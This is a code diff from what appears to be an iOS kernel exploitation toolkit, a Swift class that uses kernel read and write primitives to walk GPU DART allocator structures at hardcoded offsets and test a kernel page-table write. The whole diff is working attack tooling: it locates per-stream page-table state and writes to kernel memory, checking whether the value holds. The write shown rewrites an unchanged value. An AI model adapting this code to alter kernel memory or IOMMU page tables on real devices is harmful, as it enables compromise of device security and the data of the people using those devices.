@@ -2379,24 +2379,38 @@ final class AGXUATProbe {
             i += 1
         }
 
-        let inst = ds_kreadptr(arr)
-        guard inst != 0, ds_isvalid(inst),
-              zoneVA(inst) || kernelStatic(inst) else { return }
-        let pt = ds_kreadptr(inst &+ 0x10)
-        guard pt != 0, ds_isvalid(pt), zoneVA(pt) || kernelStatic(pt),
-              (pt & 0x3fff) == 0 else {
-            emit("DARTF: no plausible page table KVA -> no write")
+        let allocRaw = ds_kread64(obj &+ 0xc50)
+        let alloc = ds_kreadptr(obj &+ 0xc50)
+        let avp = alloc != 0 ? ds_kreadptr(alloc) : 0
+        emit(String(format: "DARTF: alloc_raw=0x%llx alloc=0x%llx avp=0x%llx",
+                    allocRaw, alloc, avp))
+        guard alloc != 0, ds_isvalid(alloc),
+              zoneVA(alloc) || kernelStatic(alloc) else {
+            emit("DARTF: no allocator -> no write")
             return
         }
-        let pte0 = safeKread(pt) ?? 0
-        let pte1 = safeKread(pt &+ 8) ?? 0
-        emit(String(format: "DARTF: pt=0x%llx pte0=0x%llx pte1=0x%llx",
-                    pt, pte0, pte1))
-        emit("DARTF: noop write pte0 (same value)")
-        ds_kwrite64(pt, pte0)
-        let back = safeKread(pt) ?? 0
-        emit(String(format: "DARTF: readback=0x%llx %@",
-                    back, back == pte0 ? "STABLE" : "REVERTED"))
+        var sid = 0
+        var wrote = false
+        while sid < 4 {
+            let stRaw = ds_kread64(alloc &+ 0x1e0 &+ UInt64(sid) &* 8)
+            let st = ds_kreadptr(alloc &+ 0x1e0 &+ UInt64(sid) &* 8)
+            emit(String(format: "DARTF: sid%d state_raw=0x%llx state=0x%llx",
+                        sid, stRaw, st))
+            if st != 0, ds_isvalid(st), zoneVA(st) || kernelStatic(st) {
+                safeWords(st, 0x30, label: "DARTF sid\(sid) state")
+                if !wrote {
+                    let pte0 = safeKread(st) ?? 0
+                    emit(String(format: "DARTF: sid%d pte0=0x%llx (noop write)", sid, pte0))
+                    ds_kwrite64(st, pte0)
+                    let back = safeKread(st) ?? 0
+                    emit(String(format: "DARTF: sid%d readback=0x%llx %@",
+                                sid, back, back == pte0 ? "STABLE" : "REVERTED"))
+                    wrote = true
+                }
+            }
+            sid += 1
+        }
+        if !wrote { emit("DARTF: no per-SID table state -> no write") }
     }
 
     private func focusedFirmware() {
